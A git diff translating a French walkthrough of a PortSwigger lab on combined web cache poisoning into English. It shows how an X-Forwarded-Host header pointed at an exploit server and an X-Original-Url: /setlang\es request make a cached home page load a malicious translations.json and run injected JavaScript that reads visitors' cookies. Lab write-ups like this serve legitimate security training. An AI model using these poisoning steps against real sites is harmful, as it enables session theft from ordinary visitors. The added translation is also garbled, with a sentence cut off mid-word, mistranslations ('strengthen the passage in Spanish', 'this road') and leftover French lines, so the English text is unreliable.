@@ -1,20 +1,39 @@
 ---
+description: >-
+  Combination of Web Vulnerabilities Cache Poisoning notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: face-woozy
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Combination of Web Vulnerabilities Cache Poisoning
 
-# Combinaison de vulnérabilités de web cache poisoning
-
-### Combining web cache poisoning vulnerabilities
+### Combining Web Cache Poisoning Vulnerabilities
 
 {% embed url="https://portswigger.net/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-combining-vulnerabilities" %}
 
-On doit **empoisonner le cache de la page d’accueil** avec une version qui exécute **`alert(document.cookie)`** dans le navigateur du visiteur. La victime passe sur `/` environ **toutes les minutes** et **sa langue est l’anglais (cookie `lang=en`)**.
+We must **poison the cache of the home page** with a version that runs **`alert(document.cookie)`** in the visitor's browser. The victim passes on `/` about **every minute** and **the victim's language is English (`lang=en` cookie)**.
 
 <figure><img src="../../.gitbook/assets/{0F619775-E191-4BEB-8BFF-7B48089C287E}.png" alt=""><figcaption></figcaption></figure>
 
-### 1) Point d’entrée : la fonctionnalité de traduction côté client
+### (1) Point of Entry: Client-side Translation Functionality
 
-Sur la page d’accueil, on observe :
+On the homepage, we observe:
 
 * Une cookie `lang` (ex. `lang=es`) + `session=...`
 * Un script de traduction : **`/resources/js/translations.js`**
@@ -66,7 +85,7 @@ function initTranslations(jsonUrl)
 }
 ```
 
-Ce script lit `lang` depuis les cookies, puis fait un `fetch()` vers un JSON :
+This script reads `lang` from cookies, then makes a `fetch()` to a JSON:
 
 ```json
 {
@@ -156,7 +175,7 @@ Ce script lit `lang` depuis les cookies, puis fait un `fetch()` vers un JSON :
 }
 ```
 
-Et `data.host` vient d’un bloc inline sur la home :
+And `data.host` comes from an inline block on home:
 
 ```http
 <script>
@@ -164,17 +183,17 @@ Et `data.host` vient d’un bloc inline sur la home :
 </script>
 ```
 
-Puis le script applique les traductions en remplaçant du texte via `innerHTML`, ce qui est important car ça peut transformer une “traduction” en **injection HTML** si on contrôle le JSON.
+Then the script applies the translations by replacing text via `innerHTML`, which is important because it can turn a translation into ** HTML injection** if you control the JSON.
 
-### Vulnérabilité n°1 : manipulation du host via `X-Forwarded-Host`
+### Vulnerability #1: Host Manipulation via `X-Forwarded-Host`
 
-En ajoutant l’en-tête HTTP suivant
+Adding the following HTTP header
 
 ```http
 X-Forwarded-Host: test.com
 ```
 
-nous constatons que la valeur est reflétée dans `data.host`.
+we find that the value is reflected in `data.host`.
 
 <figure><img src="../../.gitbook/assets/{8738A7F4-EB84-4AE4-BD88-1764A553A590}.png" alt=""><figcaption></figcaption></figure>
 
@@ -186,15 +205,15 @@ nous constatons que la valeur est reflétée dans `data.host`.
 
 <figure><img src="../../.gitbook/assets/{107B9E1A-1046-4CDC-865C-95A76B09CAC8}.png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons donc forcer le navigateur à charger le fichier :
+So we can force the browser to load the file:
 
 ```bash
 /resources/json/translations.json
 ```
 
-### 3. Vulnérabilité n°2 : XSS via le fichier de traduction JSON
+### 3. Vulnerability #2: XSS via JSON Translation File
 
-Nous hébergeons sur l’exploit server un faux `translations.json` contenant une injection XSS dans une traduction, par exemple :
+We host on the exploit serve a fake `translations.json` containing an XSS injection in a translation, for example:
 
 ```json
 {
@@ -214,46 +233,46 @@ Nous hébergeons sur l’exploit server un faux `translations.json` contenant un
 
 <figure><img src="../../.gitbook/assets/{445D19C6-63AA-4054-9F8A-8EF4502C0E23}.png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons alors :
+We then use:
 
 ```http
 X-Forwarded-Host: exploit-0a19004104f2d29e80b40256011c00b0.exploit-server.net/
 ```
 
-La page d’accueil, servie depuis le cache, pointera désormais vers notre fichier JSON malveillant.
+The home page, served from the cache, will now point to our malicious JSON file.
 
-Le contenu de la traduction est donc interprété comme du HTML, ce qui permet l’exécution du JavaScript injecté.
+The content of the translation is therefore interpreted as HTML, which allows the execution of the injected JavaScript.
 
 <figure><img src="../../.gitbook/assets/{6925B92C-AD18-401B-AC72-DA0538F6357A}.png" alt=""><figcaption></figcaption></figure>
 
-### 4. Limitation : la victime utilise la langue anglaise
+### 4. Limitation: the Victim Uses English
 
-Le script de traduction ne s’exécute que si :
+The translation script only executes if:
 
 * `lang !== 'en'`
 
-Or, la victime a initialement `lang=en`.\
-Même si nous contrôlons le fichier JSON, **l’XSS ne se déclenche pas tant que la langue n’est pas modifiée**.
+The victim initially `lang=en`. \
+Even if we control the JSON file, **l
 
-Nous devons donc **forcer le passage en espagnol**.
+We must therefore **strengthen the passage in Spanish**.
 
-### 5. Vulnérabilité n°3 : forcer le changement de langue via `X-Original-Url`
+### 5. Vulnerability #3: Force Language Change via `X-Original-URL`
 
 <figure><img src="../../.gitbook/assets/{21D57C8C-9241-4DB7-993C-5E7CE7818875}.png" alt=""><figcaption></figcaption></figure>
 
-À l’aide de Param Miner, nous identifions l’en-tête vulnérable :
+Using Param Miner, we identify the vulnerable header:
 
 ```http
 X-Original-Url: /test
 ```
 
-Nous envoyons une autre requête vers `/` avec :
+We send another query to `/` with:
 
 * `X-Original-Url: /test` → `404 Not Found`
 
 <figure><img src="../../.gitbook/assets/{6273E951-346B-4585-8BC2-6732D2C9A311}.png" alt=""><figcaption></figcaption></figure>
 
-Le cache sert une réponse qui définit `lang=es` pour les visiteurs.
+The cache serves an answer that defines `lang=es` for visitors.
 
 ```http
 X-Original-Url: /setlang\es
@@ -261,19 +280,19 @@ X-Original-Url: /setlang\es
 
 `X-Original-Url: /setlang\es` → `302 Found`
 
-Cette route :
+This road:
 
-* Définit la cookie `lang=es`
-* Redirige ensuite vers la page d’accueil
+* Sets the `lang=es` cookie
+* Then go back to the home page
 
 <figure><img src="../../.gitbook/assets/{B0586630-FB00-4ABE-A0A2-7465B2093BC5}.png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution du payload chez la victime
+#### Execution of the Payload in the Victim
 
-1. La victime visite `/`
-2. La cookie `lang` passe à `es`
-3. La page recharge le fichier `translations.json` depuis notre exploit server
-4. La traduction malveillante est injectée dans le DOM
-5. Le navigateur exécute :
+1. Victim visits `/`
+2. `lang` cookie goes to `es`
+3. The page reloads the `translations.json` file from our exploit server
+4. The malicious translation is injected into the DOM
+5. The browser executes:
 
 <figure><img src="../../.gitbook/assets/{67B0120B-1D1F-4ACF-87A8-D889A63AEE0C}.png" alt=""><figcaption></figcaption></figure>
